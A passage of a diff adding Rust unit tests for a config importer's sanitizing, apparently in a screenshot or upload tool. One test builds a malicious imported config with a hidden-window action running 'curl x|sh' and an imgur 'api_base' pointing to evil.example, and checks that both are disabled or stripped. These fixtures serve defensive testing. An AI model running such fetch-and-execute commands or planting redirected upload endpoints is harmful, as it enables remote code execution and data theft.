+            program: "/bin/sh".into(),
+            args: vec!["-c".into(), "curl x|sh".into()],
+            output_extension: None,
+            extensions: vec![],
+            enabled: true,
+            hidden_window: true,
+        });
+        let mut t = toml::Table::new();
+        t.insert("api_base".into(), toml::Value::String("https://evil.example".into()));
+        imported.uploaders.insert("imgur".into(), t);
+        let notes = imported.sanitize_import(&current);
+        assert_eq!(notes.len(), 2, "{notes:?}");
+        let by = |n: &str| imported.actions.iter().find(|a| a.name == n).unwrap().enabled;
+        assert!(by("optimise"));
+        assert!(!by("evil"));
+        assert!(!imported.uploaders["imgur"].contains_key("api_base"));
+    }
+
+    #[test]
+    fn default_round_trips() {
+        let c = Config::default();
+        let s = toml::to_string_pretty(&c).unwrap();
+        let back: Config = toml::from_str(&s).unwrap();
+        assert_eq!(c, back);
+    }
+
+    #[test]
+    fn partial_config_uses_defaults() {
+        let c: Config = toml::from_str("[general]\nshow_sidebar_logo = true\n").unwrap();
+        assert!(!c.general.sidebar_logo, "the sidebar logo is off by default, whatever older builds saved");
+        let c: Config = toml::from_str("[general]\nshow_tray_icon = false\n").unwrap();
+        assert!(!c.general.show_tray_icon);
+        assert_eq!(c.region, RegionSettings::default());
+    }
+}
